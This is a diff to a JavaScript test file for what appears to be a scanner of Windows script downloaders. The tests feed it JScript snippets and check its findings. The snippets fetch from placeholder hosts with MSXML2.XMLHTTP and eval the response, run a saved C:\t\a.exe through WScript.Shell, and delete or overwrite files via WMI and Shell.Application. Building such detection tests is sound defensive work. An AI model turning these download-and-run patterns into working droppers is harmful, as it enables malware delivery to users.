@@ -525,7 +525,8 @@ test('depending on the answer: a flow behind conditions computed from that reque
     ['if (Codec.ok(x.responseText)) { ' + save + ' }', may],
     // Behind another request's answer.
     ["var y = new ActiveXObject('MSXML2.XMLHTTP'); y.open('GET', 'http://b.example.invalid/ok', false); y.send(); if (y.status == 200) { " + save + ' }', may],
-    // An answer that may not have come (asynchronous): may.
+    // Behind the same request sent again: which answer is not known.
+    ["var a = x.responseText; x.open('GET', 'http://dl.example.invalid/next', false); x.send(); if (x.status == 200) eval(a);", [A + 'may be run as code (eval)']],
   ]) assert.deepEqual(run(XHR + t).said, want, t);
   // Rated as followed: high.
   const f = evalFinding(await scan(XHR + 'if (x.status == 200) eval(x.responseText);'));
@@ -610,6 +611,12 @@ test('files: once the script has started another program, what a file written be
       assert.deepEqual(got.slice(-1), may, cmd + wait);
     }
   }
+  // A COM call the model does not follow, and one on what it gave (a
+  // WMI delete, an archive unpacked over the folder): the same.
+  assert.deepEqual(said("GetObject('winmgmts:').Get(\"CIM_DataFile.Name='C:\\\\\\\\t\\\\\\\\a.exe'\").Delete(); sh.Run('C:\\\\t\\\\a.exe');"), may);
+  assert.deepEqual(said("new ActiveXObject('Shell.Application').NameSpace('C:\\\\t').CopyHere('C:\\\\u\\\\z.zip'); sh.Run('C:\\\\t\\\\a.exe');"), may);
+  // A call the model follows that reaches no file: as written.
+  assert.deepEqual(said("WScript.Sleep(100); sh.Run('C:\\\\t\\\\a.exe');"), [A + 'is saved to C:\\t\\a.exe and run (WScript.Shell.Run)']);
   // Exec, ShellExecute and WMI start one too.
   assert.deepEqual(said("sh.Exec('calc.exe'); sh.Run('C:\\\\t\\\\a.exe');"), may);
   assert.deepEqual(said("new ActiveXObject('Shell.Application').ShellExecute('calc.exe'); sh.Run('C:\\\\t\\\\a.exe');"), may);
